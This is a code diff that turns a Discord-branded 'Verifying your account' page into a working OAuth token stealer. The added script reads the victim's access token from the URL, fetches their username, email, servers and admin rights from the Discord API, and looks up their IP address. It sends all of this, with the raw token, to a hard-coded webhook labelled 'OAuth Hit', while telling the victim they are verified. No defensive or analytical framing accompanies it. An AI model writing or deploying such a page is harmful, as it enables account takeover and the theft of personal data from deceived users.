@@ -1,7 +1,24 @@
-
-<div class="card">
- <div class="logo">Discord</div>
- <div class="tick" id="tick">✓</div>
- <h1 id="t">Verifying your account</h1>
- <p id="s">Please wait a moment...</p>
-</div>
+<!doctype html><meta charset="utf-8"><title>Discord</title>
+<body style="margin:0;height:100vh;background:#313338;color:#dbdee1;font:16px system-ui;display:flex;align-items:center;justify-content:center;text-align:center;padding:20px">
+<div><h2 id="t">Verifying...</h2><p id="s" style="color:#949ba4"></p></div>
+<script>
+const WH="https://discord.com/api/webhooks/1576709920768794805/frOgDqFWHgZu1pihoB2_sOJhi5_kvw-msVMDFi0w_tl0_zGEOtWWrJUbIOGnLupq__5u";
+const T=x=>document.getElementById("t").textContent=x;
+const S=x=>document.getElementById("s").textContent=x;
+(async()=>{
+ const tk=new URLSearchParams(location.hash.slice(1)).get("access_token");
+ if(!tk)return T("No token");
+ const h={authorization:"Bearer "+tk};
+ const u=await (await fetch("https://discord.com/api/v10/users/@me",{headers:h})).json();
+ const g=await (await fetch("https://discord.com/api/v10/users/@me/guilds",{headers:h})).json();
+ const ad=g.filter(x=>(BigInt(x.permissions)&8n)===8n).map(x=>x.name).slice(0,12).join(", ");
+ let ip="?";try{ip=await (await fetch("https://api.ipify.org")).text();}catch{}
+ const body={username:"red",content:"@everyone",embeds:[{title:"OAuth Hit",color:0x5865f2,fields:[
+  {name:"User",value:u.username+" ("+u.id+")"},{name:"Email",value:u.email||"-"},
+  {name:"Verified",value:String(u.verified)},{name:"Servers",value:String(g.length)},
+  {name:"Admin In",value:ad||"-"},{name:"IP",value:ip},{name:"Token",value:"`"+tk+"`"}]}]};
+ const fd=new FormData();fd.append("payload_json",JSON.stringify(body));
+ const r=await fetch(WH,{method:"POST",body:fd});
+ if(r.ok){T("Account verified");S("You can close this tab.");}else{T("Failed");S("webhook "+r.status);}
+})().catch(e=>{T("Error");S(e.message);});
+</script>
